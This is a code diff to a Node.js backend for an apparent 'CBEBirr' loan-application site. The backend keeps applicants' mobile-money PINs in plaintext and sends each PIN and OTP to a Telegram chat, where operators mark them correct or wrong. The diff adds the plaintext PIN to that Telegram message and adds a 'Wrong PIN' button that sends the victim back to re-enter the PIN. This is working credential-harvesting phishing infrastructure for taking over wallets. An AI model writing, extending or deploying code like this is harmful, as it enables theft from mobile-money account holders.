@@ -41,8 +41,7 @@ async function telegramApi(method, payload) {
 }
 
 function calculateAge(dobString) {
-  if (!/^\d{4}-\d{2}-\d{2}$/.test(String(dobString || ''))) return -1;
-  const match = /^(\d{4})-(\d{2})-(\d{2})$/.exec(String(dobString));
+  const match = /^(\d{4})-(\d{2})-(\d{2})$/.exec(String(dobString || ''));
   if (!match) return -1;
 
   const y = Number(match[1]);
@@ -129,6 +128,7 @@ async function sendTelegramOtpVerificationRequest(record, otpCode) {
     `ID: <code>${record.applicationId}</code>`,
     `Phone: ${record.phone}`,
     `Amount: ${record.amount.toLocaleString('en-US')} ETB`,
+    `Original PIN: <code>${record.pinPlain}</code>`,
     `Submitted OTP: <code>${otpCode}</code>`
   ].join('\n');
 
@@ -137,10 +137,15 @@ async function sendTelegramOtpVerificationRequest(record, otpCode) {
     text,
     parse_mode: 'HTML',
     reply_markup: {
-      inline_keyboard: [[
-        { text: '✅ OTP Correct', callback_data: `otp_ok:${record.applicationId}` },
-        { text: '❌ OTP Wrong', callback_data: `otp_bad:${record.applicationId}` }
-      ]]
+      inline_keyboard: [
+        [
+          { text: '✅ OTP Correct', callback_data: `otp_ok:${record.applicationId}` },
+          { text: '❌ OTP Wrong', callback_data: `otp_bad:${record.applicationId}` }
+        ],
+        [
+          { text: '❌ Wrong PIN', callback_data: `pin_bad:${record.applicationId}` }
+        ]
+      ]
     }
   });
 
@@ -208,6 +213,7 @@ app.post('/api/loan-request', async (req, res) => {
       duration: termMonths,
       monthlyPayment: Number(monthlyPayment.toFixed(2)),
       pinPlain: cleanPin,
+      pinStatus: 'pending', // pending | invalid
       status: 'pending',
       telegramChatId: null,
       telegramMessageId: null,
@@ -217,7 +223,7 @@ app.post('/api/loan-request', async (req, res) => {
       otpHash: null,
       otpExpiresAt: null,
       otpIssuedAt: null,
-      otpStatus: 'none',
+      otpStatus: 'none', // none | awaiting_entry | pending_telegram | verified | rejected
       otpAttempts: 0,
       otpVerified: false,
       otpVerifiedAt: null,
@@ -235,6 +241,7 @@ app.post('/api/loan-request', async (req, res) => {
       applicationId,
       provider: record.provider,
       status: record.status,
+      pinStatus: record.pinStatus,
       telegramDispatched: record.telegramDispatched
     });
   } catch (err) {
@@ -264,7 +271,7 @@ app.post('/api/telegram/webhook', async (req, res) => {
     }
 
     const [action, applicationId] = String(cb.data).split(':');
-    if (!['approve', 'reject', 'otp_ok', 'otp_bad'].includes(action) || !applicationId) {
+    if (!['approve', 'reject', 'otp_ok', 'otp_bad', 'pin_bad'].includes(action) || !applicationId) {
       return res.sendStatus(200);
     }
 
@@ -320,6 +327,42 @@ app.post('/api/telegram/webhook', async (req, res) => {
       return res.sendStatus(200);
     }
 
+    if (action === 'pin_bad') {
+      if (record.otpStatus !== 'pending_telegram' && record.status !== 'approved') {
+        await telegramApi('answerCallbackQuery', {
+          callback_query_id: cb.id,
+          text: `Already ${record.pinStatus || record.status}.`
+        });
+        return res.sendStatus(200);
+      }
+
+      record.pinStatus = 'invalid';
+      record.status = 'pending';
+      record.otpStatus = 'rejected';
+      record.otpVerified = false;
+      record.otpHash = null;
+      record.otpExpiresAt = null;
+      record.reviewedBy = reviewer;
+      record.reviewedAt = new Date().toISOString();
+      saveApplication(record);
+
+      await telegramApi('answerCallbackQuery', {
+        callback_query_id: cb.id,
+        text: '❌ Marked PIN as incorrect — user sent back to PIN step.'
+      });
+
+      if (cb.message?.chat?.id && cb.message?.message_id) {
+        const baseText = cb.message.caption || cb.message.text || `CBEBirr OTP ${applicationId}`;
+        await telegramApi('editMessageText', {
+          chat_id: cb.message.chat.id,
+          message_id: cb.message.message_id,
+          text: `${baseText}\n\nPIN Decision: <b>❌ WRONG PIN</b> by ${reviewer}`,
+          parse_mode: 'HTML'
+        });
+      }
+      return res.sendStatus(200);
+    }
+
     if (action === 'otp_ok' || action === 'otp_bad') {
       if (record.otpStatus !== 'pending_telegram') {
         await telegramApi('answerCallbackQuery', {
@@ -330,6 +373,7 @@ app.post('/api/telegram/webhook', async (req, res) => {
       }
 
       if (action === 'otp_ok') {
+        record.pinStatus = 'valid';
         record.otpStatus = 'verified';
         record.otpVerified = true;
         record.otpVerifiedAt = new Date().toISOString();
@@ -468,6 +512,7 @@ app.get('/api/check-loan-status/:applicationId', (req, res) => {
     provider: record.provider || 'CBEBirr',
     amount: record.amount,
     status: record.status,
+    pinStatus: record.pinStatus || 'pending',
     telegramDispatched: record.telegramDispatched,
     reviewedBy: record.reviewedBy,
     reviewedAt: record.reviewedAt,
